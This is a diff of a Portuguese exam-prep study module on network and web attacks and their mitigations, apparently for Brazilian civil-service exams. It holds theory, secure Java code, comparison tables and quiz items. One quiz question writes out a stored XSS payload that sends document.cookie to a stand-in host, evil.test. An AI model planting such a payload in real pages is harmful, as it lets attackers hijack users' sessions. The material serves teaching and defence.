@@ -1,128 +1,333 @@
 ---
-slug: "network-app-attacks"
-title: "Ataques a Redes e Aplicações"
-subtitle: "DoS/DDoS, botnets, Ping da Morte, UDP/MAC flood, IP/ARP spoofing, DNS poisoning, buffer overflow, SQLi, XSS, phishing e zero-day."
-moduleId: "security"
+slug: network-app-attacks
+title: Ataques a Redes e Aplicações
+subtitle: DoS/DDoS, botnets, Ping da Morte, UDP/MAC flood, IP/ARP spoofing, DNS poisoning, buffer overflow, SQLi, XSS, phishing e zero-day.
+moduleId: security
 theory:
-  - title: "1. DoS, DDoS, Botnets, UDP Flood e Ping da Morte"
-    summary: "Ataques voltados à quebra do pilar de DISPONIBILIDADE, exaurindo banda, tabelas de estado ou CPU dos alvos."
-    keyPoints:
-      - "DoS (1 origem) vs DDoS (múltiplas origens coordenadas por uma Botnet de dispositivos comprometidos/zumbis sob comando C2)."
-      - "UDP Flood: envia enxurrada de datagramas UDP para portas aleatórias saturando banda e gerando ICMP Port Unreachable."
-      - "Ping da Morte (Ping of Death): ataque clássico que enviava pacote ICMP fragmentado cuja remontagem excedia 65.535 bytes (limite IPv4), travando pilhas TCP/IP antigas."
-  - title: "2. MAC Flooding, IP Spoofing, ARP Spoofing e DNS Poisoning"
-    summary: "Ataques de manipulação de endereçamento e resolução nas camadas 2, 3 e 7."
-    keyPoints:
-      - "MAC Flooding (L2): inunda o switch com milhares de MACs falsos até lotar a tabela CAM, forçando o switch a operar como Hub (Fail-Open / flooding); mitigado com Port Security."
-      - "IP Spoofing (L3): falsifica o IP de origem no cabeçalho IP (comum em DDoS por amplificação/reflexão DNS/NTP); mitigado com BCP 38 (uRPF)."
-      - "ARP Spoofing / Poisoning (L2/L3): envia ARP Replies falsos associando o MAC do atacante ao IP do gateway, viabilizando Man-in-the-Middle (MitM) na LAN; mitigado com Dynamic ARP Inspection (DAI)."
-      - "DNS Poisoning (Cache Poisoning): injeta registros falsos no cache do resolvedor DNS desviando usuários para servidores maliciosos; mitigado com DNSSEC."
-  - title: "3. Buffer Overflow, SQL Injection (SQLi) e Cross-Site Scripting (XSS)"
-    summary: "Vulnerabilidades clássicas de desenvolvimento seguro e camada de aplicação."
-    keyPoints:
-      - "Buffer Overflow: escrita além dos limites alocados na memória (stack/heap), permitindo sobrescrever endereço de retorno e executar código arbitrário; mitigado com ASLR, DEP/NX, Stack Canaries e linguagens memory-safe."
-      - "SQL Injection (SQLi): entrada do usuário é concatenada diretamente em queries SQL alterando a lógica no banco; mitigado com Prepared Statements (consultas parametrizadas)."
-      - "XSS (Refletido, Armazenado e DOM-based): injeção de JavaScript malicioso executado no NAVEGADOR da vítima (roubo de sessão/tokens); mitigado com escape contextual e Content Security Policy (CSP)."
-    cebraspeTraps:
-      - "PEGADINHA: 'No ataque XSS, o código malicioso é executado diretamente no servidor de banco de dados' -> ERRADO! XSS executa no navegador (client-side) da vítima; quem ataca o banco de dados é o SQL Injection."
-  - title: "4. Phishing e Zero-Day Exploits"
-    summary: "Ameaças baseadas em engenharia social e exploração de falhas inéditas."
-    keyPoints:
-      - "Phishing (e Spear Phishing direcionado): engenharia social para roubar credenciais ou induzir execução de malware; mitigado com FIDO2/WebAuthn (vinculado à origem) e DMARC."
-      - "Zero-Day Exploit: exploração de vulnerabilidade recém-descoberta para a qual ainda não existe patch oficial nem assinatura de antivírus (dia zero de proteção)."
+- title: 1. DoS, DDoS, Botnets, UDP Flood e Ping da Morte
+  summary: Ataques voltados à quebra do pilar de DISPONIBILIDADE, exaurindo banda, tabelas de estado ou CPU dos alvos.
+  keyPoints:
+  - DoS (1 origem) vs DDoS (múltiplas origens coordenadas por uma Botnet de dispositivos comprometidos/zumbis sob comando C2).
+  - 'UDP Flood: envia enxurrada de datagramas UDP para portas aleatórias saturando banda e gerando ICMP Port Unreachable.'
+  - 'Ping da Morte (Ping of Death): ataque clássico que enviava pacote ICMP fragmentado cuja remontagem excedia 65.535 bytes (limite IPv4), travando pilhas TCP/IP antigas.'
+- title: 2. MAC Flooding, IP Spoofing, ARP Spoofing e DNS Poisoning
+  summary: Ataques de manipulação de endereçamento e resolução nas camadas 2, 3 e 7.
+  keyPoints:
+  - 'MAC Flooding (L2): inunda o switch com milhares de MACs falsos até lotar a tabela CAM, forçando o switch a operar como Hub (Fail-Open / flooding); mitigado com Port Security.'
+  - 'IP Spoofing (L3): falsifica o IP de origem no cabeçalho IP (comum em DDoS por amplificação/reflexão DNS/NTP); mitigado com BCP 38 (uRPF).'
+  - 'ARP Spoofing / Poisoning (L2/L3): envia ARP Replies falsos associando o MAC do atacante ao IP do gateway, viabilizando Man-in-the-Middle (MitM) na LAN; mitigado com Dynamic ARP Inspection (DAI).'
+  - 'DNS Poisoning (Cache Poisoning): injeta registros falsos no cache do resolvedor DNS desviando usuários para servidores maliciosos; mitigado com DNSSEC.'
+- title: 3. Buffer Overflow, SQL Injection (SQLi) e Cross-Site Scripting (XSS)
+  summary: Vulnerabilidades clássicas de desenvolvimento seguro e camada de aplicação.
+  keyPoints:
+  - 'Buffer Overflow: escrita além dos limites alocados na memória (stack/heap), permitindo sobrescrever endereço de retorno e executar código arbitrário; mitigado com ASLR, DEP/NX, Stack Canaries e linguagens memory-safe.'
+  - 'SQL Injection (SQLi): entrada do usuário é concatenada diretamente em queries SQL alterando a lógica no banco; mitigado com Prepared Statements (consultas parametrizadas).'
+  - 'XSS (Refletido, Armazenado e DOM-based): injeção de JavaScript malicioso executado no NAVEGADOR da vítima (roubo de sessão/tokens); mitigado com escape contextual e Content Security Policy (CSP).'
+  cebraspeTraps:
+  - 'PEGADINHA: ''No ataque XSS, o código malicioso é executado diretamente no servidor de banco de dados'' -> ERRADO! XSS executa no navegador (client-side) da vítima; quem ataca o banco de dados é o SQL Injection.'
+- title: 4. Phishing e Zero-Day Exploits
+  summary: Ameaças baseadas em engenharia social e exploração de falhas inéditas.
+  keyPoints:
+  - 'Phishing (e Spear Phishing direcionado): engenharia social para roubar credenciais ou induzir execução de malware; mitigado com FIDO2/WebAuthn (vinculado à origem) e DMARC.'
+  - 'Zero-Day Exploit: exploração de vulnerabilidade recém-descoberta para a qual ainda não existe patch oficial nem assinatura de antivírus (dia zero de proteção).'
 tradeoffs:
-  - approach: "WAF na Borda vs Correção Segura no Código (SQLi / XSS)"
-    strengths: "WAF oferece proteção virtual imediata (virtual patching) para aplicações legadas enquanto o código não é corrigido."
-    weaknesses: "Regras de WAF podem ser contornadas com encoding criativo e não substituem consultas parametrizadas nem escape contextual."
-    bestFor: "Usar WAF como camada adicional de defesa, nunca como desculpa para concatenar SQL ou renderizar HTML sem sanitização."
-  - approach: "Rate Limiting por IP vs Scrubbing DDoS + Anycast"
-    strengths: "Rate limiting local é barato para abusos de poucos IPs; Anycast + scrubbing absorve centenas de Gbps de botnets antes do link da empresa saturar."
-    weaknesses: "Rate limiting no servidor de origem não resolve se o link de entrada já estiver entupido por UDP Flood."
-    bestFor: "Rate limit na aplicação para abuso L7 e CDN/Scrubbing upstream para DDoS volumétrico."
-  - approach: "Linguagens Memory-Safe vs Hardening de Binários (Buffer Overflow)"
-    strengths: "Linguagens como Java, Go e Rust eliminam classes inteiras de buffer overflow por verificação de limites/gestão de memória; ASLR/DEP mitigam exploração em C/C++."
-    weaknesses: "Hardening (ASLR/Canaries) dificulta o exploit mas não elimina o bug de memória subjacente."
-    bestFor: "Preferir linguagens memory-safe em novos serviços e compilar C/C++ com `-fstack-protector-strong`, ASLR e DEP."
+- approach: WAF na Borda vs Correção Segura no Código (SQLi / XSS)
+  strengths: WAF oferece proteção virtual imediata (virtual patching) para aplicações legadas enquanto o código não é corrigido.
+  weaknesses: Regras de WAF podem ser contornadas com encoding criativo e não substituem consultas parametrizadas nem escape contextual.
+  bestFor: Usar WAF como camada adicional de defesa, nunca como desculpa para concatenar SQL ou renderizar HTML sem sanitização.
+- approach: Rate Limiting por IP vs Scrubbing DDoS + Anycast
+  strengths: Rate limiting local é barato para abusos de poucos IPs; Anycast + scrubbing absorve centenas de Gbps de botnets antes do link da empresa saturar.
+  weaknesses: Rate limiting no servidor de origem não resolve se o link de entrada já estiver entupido por UDP Flood.
+  bestFor: Rate limit na aplicação para abuso L7 e CDN/Scrubbing upstream para DDoS volumétrico.
+- approach: Linguagens Memory-Safe vs Hardening de Binários (Buffer Overflow)
+  strengths: Linguagens como Java, Go e Rust eliminam classes inteiras de buffer overflow por verificação de limites/gestão de memória; ASLR/DEP mitigam exploração em C/C++.
+  weaknesses: Hardening (ASLR/Canaries) dificulta o exploit mas não elimina o bug de memória subjacente.
+  bestFor: Preferir linguagens memory-safe em novos serviços e compilar C/C++ com `-fstack-protector-strong`, ASLR e DEP.
 failureModes:
-  - name: "ARP Spoofing Transformando Switch em Ponto de Interceptação MitM"
-    symptom: "Atacante na mesma VLAN envia respostas ARP falsas; todo o tráfego da sub-rede passa pela máquina dele antes do roteador."
-    mitigation: "Ativar Dynamic ARP Inspection (DAI) com DHCP Snooping nos switches L2 e usar criptografia ponta a ponta (TLS/HTTPS)."
-  - name: "SQL Injection em Endpoint de Busca Extraindo Tabela de Usuários"
-    symptom: "Parâmetro concatenado em query SQL permite `UNION SELECT` expondo hashes de senha e tokens."
-    mitigation: "Usar exclusivamente Prepared Statements / ORM parametrizado e conta de banco com menor privilégio."
-  - name: "Roubo de Credencial por Phishing Superando MFA Baseado em SMS/TOTP"
-    symptom: "Usuário digita senha e código TOTP em proxy reverso de phishing (AiTM), que captura o cookie de sessão válido."
-    mitigation: "Adotar chaves FIDO2/WebAuthn (Passkeys), vinculadas criptograficamente ao domínio real."
+- name: ARP Spoofing Transformando Switch em Ponto de Interceptação MitM
+  symptom: Atacante na mesma VLAN envia respostas ARP falsas; todo o tráfego da sub-rede passa pela máquina dele antes do roteador.
+  mitigation: Ativar Dynamic ARP Inspection (DAI) com DHCP Snooping nos switches L2 e usar criptografia ponta a ponta (TLS/HTTPS).
+- name: SQL Injection em Endpoint de Busca Extraindo Tabela de Usuários
+  symptom: Parâmetro concatenado em query SQL permite `UNION SELECT` expondo hashes de senha e tokens.
+  mitigation: Usar exclusivamente Prepared Statements / ORM parametrizado e conta de banco com menor privilégio.
+- name: Roubo de Credencial por Phishing Superando MFA Baseado em SMS/TOTP
+  symptom: Usuário digita senha e código TOTP em proxy reverso de phishing (AiTM), que captura o cookie de sessão válido.
+  mitigation: Adotar chaves FIDO2/WebAuthn (Passkeys), vinculadas criptograficamente ao domínio real.
 codeExample:
-  title: "Prevenção Prática de SQL Injection (PreparedStatement) e XSS (Escape + CSP) em Java"
-  language: "java"
-  summary: "Compara o padrão vulnerável por concatenação com o uso seguro de PreparedStatement e Content-Security-Policy."
-  code: |
-    // 1) SQL Injection — NUNCA concatenar entrada do usuário:
-    // String sql = "SELECT * FROM users WHERE email = '" + email + "'"; // VULNERÁVEL!
-
-    // Forma segura: PreparedStatement trata a entrada estritamente como dado
-    String sql = "SELECT id, name, role FROM users WHERE email = ?";
-    try (PreparedStatement ps = connection.prepareStatement(sql)) {
-      ps.setString(1, email);
-      try (ResultSet rs = ps.executeQuery()) {
-        // processar resultado com segurança
-      }
-    }
-
-    // 2) XSS — Escape contextual no template + HttpOnly + CSP restritiva
-    response.setHeader("Content-Security-Policy",
-        "default-src 'self'; script-src 'self'; object-src 'none'; base-uri 'self'");
-    Cookie sessionCookie = new Cookie("SID", token);
-    sessionCookie.setHttpOnly(true);
-    sessionCookie.setSecure(true);
+  title: Prevenção Prática de SQL Injection (PreparedStatement) e XSS (Escape + CSP) em Java
+  language: java
+  summary: Compara o padrão vulnerável por concatenação com o uso seguro de PreparedStatement e Content-Security-Policy.
+  code: "// 1) SQL Injection — NUNCA concatenar entrada do usuário:\n// String sql = \"SELECT * FROM users WHERE email = '\" + email + \"'\"; // VULNERÁVEL!\n\n// Forma segura: PreparedStatement trata a entrada estritamente como dado\nString sql = \"SELECT id, name, role FROM users WHERE email = ?\";\ntry (PreparedStatement ps = connection.prepareStatement(sql)) {\n  ps.setString(1, email);\n  try (ResultSet rs = ps.executeQuery()) {\n    // processar resultado com segurança\n  }\n}\n\n// 2) XSS — Escape contextual no template + HttpOnly + CSP restritiva\nresponse.setHeader(\"Content-Security-Policy\",\n    \"default-src 'self'; script-src 'self'; object-src 'none'; base-uri 'self'\");\nCookie sessionCookie = new Cookie(\"SID\", token);\nsessionCookie.setHttpOnly(true);\nsessionCookie.setSecure(true);\n"
 quiz:
-  - id: "atk-l2-lan"
-    question: "Qual ataque na camada de enlace (L2) envia milhares de endereços MAC falsos para lotar a tabela CAM de um switch e fazê-lo replicar tráfego para todas as portas?"
-    options:
-      - "SQL Injection"
-      - "MAC Flooding"
-      - "DNS Poisoning"
-      - "Ping da Morte"
-    correctIndex: 1
-    explanation: "O MAC Flooding esgota a tabela CAM do switch, fazendo com que ele passe a inundar (flood) quadros para todas as portas como um hub."
-  - id: "atk-arp-spoof"
-    question: "Qual é o objetivo do ataque de ARP Spoofing em uma rede local?"
-    options:
-      - "Associar o endereço MAC do atacante ao IP de outro host (geralmente o gateway) para interceptar ou alterar pacotes (MitM)"
-      - "Corromper a stack de memória de um servidor C++"
-      - "Saturar portas UDP aleatórias pela Internet"
-      - "Injetar tags <script> no navegador"
-    correctIndex: 0
-    explanation: "O ARP Spoofing envia respostas ARP falsas na LAN para envenenar o cache ARP das vítimas e redirecionar o tráfego pelo atacante."
-  - id: "atk-sqli-xss"
-    question: "Qual par ataque → mitigação estrutural está corretamente associado?"
-    options:
-      - "SQL Injection → Prepared Statements (queries parametrizadas)"
-      - "XSS → Desabilitar HTTPS"
-      - "Buffer Overflow → Aumentar o TTL do DNS"
-      - "DDoS → Usar cookies HttpOnly"
-    correctIndex: 0
-    explanation: "Queries parametrizadas (Prepared Statements) separam código SQL de dados do usuário, neutralizando SQL Injection."
-  - id: "atk-botnet-zeroday"
-    question: "Como se relacionam Botnets e DDoS, e o que define um exploit Zero-Day?"
-    options:
-      - "Botnet é um conjunto de dispositivos comprometidos usados para amplificar DDoS; Zero-Day explora uma vulnerabilidade ainda desconhecida ou sem correção oficial"
-      - "Botnet é um firewall L7; Zero-Day é um ataque de Ping da Morte"
-      - "Botnet atua apenas em Wi-Fi WEP; Zero-Day é sinônimo de phishing"
-      - "Ambos ocorrem exclusivamente por ARP Spoofing"
-    correctIndex: 0
-    explanation: "Botnets reúnem hosts zumbis controlados remotamente para gerar tráfego massivo de DDoS; Zero-Day explora falhas antes da existência ou aplicação de patch."
+- id: atk-fgv-1
+  bank: FGV
+  format: multiple-choice
+  question: 'Durante um teste de intrusão autorizado na rede local (LAN) de uma corretora, o pentester enviou milhares de quadros Ethernet com endereços MAC de origem aleatórios em uma única porta do switch de acesso. Após esgotar a tabela CAM do equipamento, o switch passou a replicar quadros unicast para todas as portas da VLAN, permitindo captura passiva de tráfego alheio. Esse ataque e sua respectiva contramedida são:'
+  options:
+  - IP Spoofing e BCP 38
+  - MAC Flooding e Port Security limitando a quantidade de MACs por porta
+  - DNS Cache Poisoning e DNSSEC
+  - Ping da Morte e bloqueio de ICMP Echo
+  - XSS Armazenado e Content-Security-Policy
+  correctIndex: 1
+  explanation: O MAC Flooding esgota a tabela CAM (MAC address table) do switch, forçando-o a inundar tráfego como um hub; Port Security limita o número de MACs aprendidos por interface.
+- id: atk-fgv-2
+  bank: FGV
+  format: multiple-choice
+  question: Um analista de banco clicou em um link de e-mail corporativo falso (spear phishing) idêntico ao portal interno e informou usuário, senha e código TOTP de 6 dígitos em um proxy reverso controlado pelo atacante (Adversary-in-the-Middle), que capturou o cookie de sessão autenticado. Qual mecanismo de autenticação mitiga estruturalmente esse tipo de phishing por estar vinculado criptograficamente ao domínio legítimo?
+  options:
+  - Aumento do tamanho da senha para 10 caracteres
+  - Chave de segurança FIDO2 / WebAuthn (Passkeys)
+  - Envio do código OTP por SMS
+  - Habilitação de ICMP Echo no firewall
+  - Troca do switch Layer 2 por Hub
+  correctIndex: 1
+  explanation: FIDO2/WebAuthn assina o desafio incluindo a origem (RP ID / domínio) validada pelo navegador, impedindo que um domínio de phishing reutilize a resposta criptográfica.
+- id: atk-fgv-3
+  bank: FGV
+  format: multiple-choice
+  question: 'Em uma aplicação web bancária em Java, um campo de comentário é salvo no banco de dados e posteriormente exibido na tela de atendimento de outros operadores sem escape HTML. Um atacante inseriu `<script>fetch(''https://evil.test/?c=''+document.cookie)</script>`, sequestrando sessões de operadores. Esse ataque e duas defesas eficazes são:'
+  options:
+  - SQL Injection; Prepared Statements e índice B-Tree
+  - XSS Armazenado (Stored XSS); escape contextual na saída e cookie de sessão com flag HttpOnly + CSP
+  - Buffer Overflow; ASLR e Stack Canaries
+  - ARP Spoofing; Dynamic ARP Inspection e DHCP Snooping
+  - UDP Flood; Anycast e scrubbing center
+  correctIndex: 1
+  explanation: Trata-se de XSS Armazenado (execução no navegador dos operadores). Escape contextual impede a interpretação como script, HttpOnly impede leitura de cookie via JS e CSP restringe origens de script.
+- id: atk-fgv-4
+  bank: FGV
+  format: multiple-choice
+  question: Um serviço crítico em C++ recebeu entrada de rede sem verificação de comprimento e sofreu sobrescrita do endereço de retorno na pilha (stack), permitindo redirecionar o fluxo de execução. Além da correção do código com verificação de limites, quais proteções de compilação/SO dificultam a exploração desse tipo de falha?
+  options:
+  - ASLR (Address Space Layout Randomization), DEP/NX (pilha não executável) e Stack Canaries
+  - SPF, DKIM e DMARC
+  - NAT, PAT e DHCP Snooping
+  - Prepared Statements e CORS
+  - DNSSEC e BGP RPKI
+  correctIndex: 0
+  explanation: ASLR randomiza endereços de memória, DEP/NX marca a stack como não executável e Stack Canaries detectam corrupção da pilha antes do retorno da função.
+- id: atk-fgv-5
+  bank: FGV
+  format: multiple-choice
+  question: Um portal governamental sofreu ataque DDoS volumétrico por amplificação DNS/NTP utilizando IP Spoofing, saturando completamente o link de entrada da instituição antes mesmo de os pacotes alcançarem o firewall local. Por que o rate limiting configurado apenas no firewall interno não resolveu o incidente?
+  options:
+  - Porque o rate limiting local só atua após o tráfego já ter congestionado o enlace de acesso; a mitigação exige centro de limpeza (scrubbing) upstream / Anycast e filtragem de origem (BCP 38) na rede
+  - Porque DNS utiliza apenas TCP porta 80
+  - Porque firewalls não processam pacotes IPv4
+  - Porque IP Spoofing só ocorre na camada de enlace Ethernet
+  - Porque UDP não possui cabeçalho IP
+  correctIndex: 0
+  explanation: Quando o volume excede a capacidade do link de entrada, descartar pacotes localmente no firewall não libera o enlace já saturado; é necessário scrubbing/Anycast upstream.
+- id: atk-ceb-1
+  bank: CEBRASPE
+  format: cebraspe-ce
+  question: (Inédita — Cebraspe) No ataque de Cross-Site Scripting (XSS), o código malicioso injetado é executado diretamente no servidor de banco de dados da aplicação.
+  options:
+  - Certo
+  - Errado
+  correctIndex: 1
+  explanation: Errado. O XSS executa no navegador da vítima (client-side); quem ataca o banco de dados é o SQL Injection.
+- id: atk-ceb-2
+  bank: CEBRASPE
+  format: cebraspe-ce
+  question: (Inédita — Cebraspe) O uso de consultas parametrizadas (Prepared Statements) constitui contramedida estrutural contra SQL Injection ao separar a estrutura do comando SQL dos dados fornecidos pelo usuário.
+  options:
+  - Certo
+  - Errado
+  correctIndex: 0
+  explanation: Certo. Com Prepared Statements, a entrada do usuário é tratada estritamente como parâmetro literal, nunca como sintaxe SQL executável.
+- id: atk-ceb-3
+  bank: CEBRASPE
+  format: cebraspe-ce
+  question: (Inédita — Cebraspe) O ataque ARP Spoofing explora a ausência de autenticação nativa no protocolo ARP na rede local, permitindo ao atacante associar seu endereço MAC ao IP do gateway para realizar Man-in-the-Middle.
+  options:
+  - Certo
+  - Errado
+  correctIndex: 0
+  explanation: Certo. Hosts aceitam ARP Replies gratuitos/forjados sem autenticação nativa; a mitigação em switches gerenciáveis é o Dynamic ARP Inspection (DAI).
+- id: atk-ceb-4
+  bank: CEBRASPE
+  format: cebraspe-ce
+  question: (Inédita — Cebraspe) Uma vulnerabilidade Zero-Day caracteriza-se por já possuir correção oficial (patch) publicada há mais de 90 dias pelo fabricante, bastando atualizar as assinaturas do antivírus tradicional.
+  options:
+  - Certo
+  - Errado
+  correctIndex: 1
+  explanation: Errado. Zero-Day é justamente a vulnerabilidade recém-descoberta ou explorada para a qual ainda não há patch oficial nem assinatura prévia (zero dias de proteção).
+- id: atk-ceb-5
+  bank: CEBRASPE
+  format: cebraspe-ce
+  question: (Inédita — Cebraspe) O ataque conhecido como Ping da Morte (Ping of Death) enviava pacotes ICMP fragmentados cuja remontagem ultrapassava o limite máximo de 65.535 bytes do datagrama IPv4.
+  options:
+  - Certo
+  - Errado
+  correctIndex: 0
+  explanation: Certo. Em pilhas TCP/IP antigas, a remontagem de fragmentos somando mais de 65.535 bytes causava estouro de buffer e travamento do sistema.
+- id: atk-ceb-6
+  bank: CEBRASPE
+  format: cebraspe-ce
+  question: (Inédita — Cebraspe) A principal diferença entre um ataque DoS e um DDoS reside no fato de o DDoS utilizar múltiplas origens distribuídas, frequentemente coordenadas por meio de uma botnet controlada por infraestrutura C2.
+  options:
+  - Certo
+  - Errado
+  correctIndex: 0
+  explanation: Certo. DoS parte de uma única origem; DDoS coordena múltiplas máquinas comprometidas (zumbis/botnet).
+- id: atk-ceb-7
+  bank: CEBRASPE
+  format: cebraspe-ce
+  question: (Inédita — Cebraspe) O MAC Flooding tem como objetivo corromper o registro DNS autoritativo de um domínio na Internet pública.
+  options:
+  - Certo
+  - Errado
+  correctIndex: 1
+  explanation: Errado. MAC Flooding atua na camada 2 (LAN) lotando a tabela CAM do switch; o ataque que injeta registros falsos no cache DNS é o DNS Cache Poisoning.
+- id: atk-ceb-8
+  bank: CEBRASPE
+  format: cebraspe-ce
+  question: (Inédita — Cebraspe) A prática de Ingress Filtering (BCP 38 / uRPF) auxilia na prevenção de ataques baseados em IP Spoofing ao descartar pacotes cujo endereço IP de origem não é roteável pela interface de entrada.
+  options:
+  - Certo
+  - Errado
+  correctIndex: 0
+  explanation: Certo. BCP 38 / uRPF valida se o IP de origem é consistente com a sub-rede esperada naquela interface, barrando tráfego com origem forjada.
+- id: atk-ceb-9
+  bank: CEBRASPE
+  format: cebraspe-ce
+  question: (Inédita — Cebraspe) Linguagens memory-safe como Rust e Java reduzem drasticamente a ocorrência de Buffer Overflow em comparação com C/C++ por realizarem verificação automática de limites e gestão segura de memória.
+  options:
+  - Certo
+  - Errado
+  correctIndex: 0
+  explanation: Certo. A verificação automática de limites (bounds checking) elimina a classe tradicional de estouro de buffer presente em ponteiros crus de C/C++.
+- id: atk-ceb-10
+  bank: CEBRASPE
+  format: cebraspe-ce
+  question: (Inédita — Cebraspe) A implantação de um Web Application Firewall (WAF) na borda elimina por completo a necessidade de corrigir consultas SQL concatenadas no código-fonte da aplicação.
+  options:
+  - Certo
+  - Errado
+  correctIndex: 1
+  explanation: Errado. O WAF atua como camada compensatória (virtual patching), mas pode ser contornado por técnicas de encoding; a correção definitiva exige Prepared Statements no código.
 interviewQuestions:
-  - prompt: "Diferencie IP Spoofing, ARP Spoofing e DNS Poisoning quanto à camada e ao mecanismo."
-    strongAnswerHint: "ARP Spoofing atua em L2 na LAN associando IP a MAC falso; IP Spoofing atua em L3 falsificando o IP de origem do pacote; DNS Poisoning atua na resolução de nomes (L7/UDP 53) inserindo registros falsos no cache."
-  - prompt: "Como explicar a diferença entre SQL Injection e XSS para um desenvolvedor júnior?"
-    strongAnswerHint: "SQLi ataca o servidor/banco manipulando consultas SQL por falta de parametrização; XSS ataca o navegador do usuário executando scripts maliciosos por falta de escape/sanitização."
+- prompt: Diferencie IP Spoofing, ARP Spoofing e DNS Poisoning quanto à camada e ao mecanismo.
+  strongAnswerHint: ARP Spoofing atua em L2 na LAN associando IP a MAC falso; IP Spoofing atua em L3 falsificando o IP de origem do pacote; DNS Poisoning atua na resolução de nomes (L7/UDP 53) inserindo registros falsos no cache.
+- prompt: Como explicar a diferença entre SQL Injection e XSS para um desenvolvedor júnior?
+  strongAnswerHint: SQLi ataca o servidor/banco manipulando consultas SQL por falta de parametrização; XSS ataca o navegador do usuário executando scripts maliciosos por falta de escape/sanitização.
 furtherReading:
-  - title: "OWASP Top 10 Web Application Security Risks"
-    url: "https://owasp.org/www-project-top-ten/"
-    note: "Catálogo referência de vulnerabilidades de aplicação incluindo Injection (SQLi) e XSS."
-  - title: "OWASP Cheat Sheet Series — SQL Injection & XSS Prevention"
-    url: "https://cheatsheetseries.owasp.org/"
-    note: "Guias práticos de prevenção segura no código."
+- title: OWASP Top 10 Web Application Security Risks
+  url: https://owasp.org/www-project-top-ten/
+  note: Catálogo referência de vulnerabilidades de aplicação incluindo Injection (SQLi) e XSS.
+- title: OWASP Cheat Sheet Series — SQL Injection & XSS Prevention
+  url: https://cheatsheetseries.owasp.org/
+  note: Guias práticos de prevenção segura no código.
+comparativeTables:
+- title: Ataques em Camadas de Rede e Transporte (L2 / L3 / L4 / DNS)
+  headers:
+  - Ataque
+  - Camada
+  - Mecanismo de Exploração
+  - Impacto Principal
+  - Contramedida Estrutural
+  rows:
+  - - MAC Flooding
+    - L2 (Enlace)
+    - Inunda tabela CAM do switch com MACs falsos até lotar
+    - Switch entra em fail-open (flood como Hub), expondo tráfego
+    - Port Security (limite de MACs por porta)
+  - - ARP Spoofing / Poisoning
+    - L2/L3
+    - Envia ARP Replies falsos associando MAC do atacante ao IP do gateway
+    - Man-in-the-Middle (MitM) na LAN
+    - Dynamic ARP Inspection (DAI) + DHCP Snooping
+  - - IP Spoofing
+    - L3 (Rede)
+    - Falsifica IP de origem no cabeçalho IP
+    - DDoS por reflexão/amplificação (DNS/NTP) e evasão
+    - Ingress Filtering (BCP 38 / uRPF)
+  - - UDP Flood / DDoS Botnet
+    - L3/L4
+    - Enxurrada de datagramas UDP de múltiplos zumbis C2
+    - Exaustão de banda/estado (Indisponibilidade)
+    - Anycast + Scrubbing Center upstream + Rate limit
+  - - Ping da Morte
+    - L3 (ICMP)
+    - Fragmentos ICMP cuja remontagem excede 65.535 bytes
+    - Buffer overflow / travamento em pilhas IPv4 antigas
+    - Validação de tamanho na remontagem / patches de SO
+  - - DNS Cache Poisoning
+    - L7 (DNS)
+    - Injeta registro A/AAAA falso no cache do resolvedor
+    - Desvio silencioso de usuários para site malicioso
+    - DNSSEC (assinatura RRSIG/DS) + randomização de porta/TXID
+- title: Ataques de Memória, Aplicação Web e Engenharia Social
+  headers:
+  - Ataque
+  - Alvo da Execução
+  - Causa Raiz
+  - Contramedida Primária
+  rows:
+  - - Buffer Overflow
+    - Memória do servidor/binário (stack/heap)
+    - Escrita sem verificação de limites em C/C++
+    - Linguagens memory-safe, ASLR, DEP/NX, Stack Canaries
+  - - SQL Injection (SQLi)
+    - SGBD (banco de dados)
+    - Concatenação direta de entrada do usuário em comando SQL
+    - Prepared Statements / consultas parametrizadas
+  - - XSS (Refletido/Armazenado/DOM)
+    - Navegador da vítima (client-side)
+    - Renderização de HTML/JS não escapado
+    - Escape contextual, CSP e cookies HttpOnly
+  - - Phishing / Spear Phishing (AiTM)
+    - Usuário + Sessão/Credencial
+    - Engenharia social / proxy reverso capturando TOTP/cookies
+    - FIDO2/WebAuthn (vinculado ao domínio) + DMARC
+  - - Zero-Day Exploit
+    - Software vulnerável sem patch
+    - Falha desconhecida do fabricante (dia zero de correção)
+    - Defesa em profundidade, segmentação, WAF/IPS comportamental e EDR
+normativeRefs:
+- norm: OWASP Top 10 (A03:2021 Injection)
+  item: Injection (SQLi, XSS e correlatos)
+  summary: Classificação e prevenção de injeção SQL e Cross-Site Scripting.
+  url: https://owasp.org/Top10/A03_2021-Injection/
+- norm: BCP 38 / RFC 2827
+  item: 'Network Ingress Filtering: Defeating Denial of Service Attacks which employ IP Source Address Spoofing'
+  summary: Filtragem de pacotes com IP de origem forjado na borda dos provedores/redes.
+  url: https://datatracker.ietf.org/doc/html/rfc2827
+- norm: RFC 4033–4035
+  item: DNS Security Extensions (DNSSEC)
+  summary: Autenticidade e integridade de respostas DNS contra cache poisoning.
+  url: https://datatracker.ietf.org/doc/html/rfc4033
+- norm: MITRE ATT&CK (T1566 / T1190)
+  item: Phishing & Exploit Public-Facing Application
+  summary: Mapeamento tático de engenharia social e exploração de aplicações expostas.
+  url: https://attack.mitre.org/techniques/T1566/
+appliedScenario:
+  title: 'Incidente Combinado em Banco Digital: ARP Spoofing Interno + SQLi/XSS + DDoS'
+  context: Durante janela de alta movimentação, um banco digital detecta lentidão severa na borda por UDP Flood vindo de milhares de IPs, enquanto internamente uma estação comprometida por phishing tenta interceptar tráfego da VLAN administrativa e explorar uma intranet legada.
+  architectureFlow:
+  - 'Mitigação em camadas: scrubbing center Anycast absorve o DDoS volumétrico antes do link; nos switches de acesso, DHCP Snooping + Dynamic ARP Inspection (DAI) e Port Security bloqueiam ARP Spoofing e MAC Flooding; a intranet recebe patch com Prepared Statements, escape contextual + CSP e autenticação FIDO2/WebAuthn para administradores.'
+  - Rate limiting local não resolve UDP Flood se o enlace de entrada já estiver saturado; a absorção precisa ocorrer upstream.
+  - WAF oferece virtual patching temporário contra SQLi/XSS, mas não substitui Prepared Statements no código.
+  - MFA via SMS/TOTP é vulnerável a phishing AiTM; FIDO2 vincula criptograficamente a autenticação à origem real.
+  examTakeaway: Rate limiting local não resolve UDP Flood se o enlace de entrada já estiver saturado; a absorção precisa ocorrer upstream. | WAF oferece virtual patching temporário contra SQLi/XSS, mas não substitui Prepared Statements no código. | MFA via SMS/TOTP é vulnerável a phishing AiTM; FIDO2 vincula criptograficamente a autenticação à origem real.
+discursivas:
+- bank: FGV
+  exam: BACEN 2026 — Auditor (Perfil 4)
+  maxLines: 30
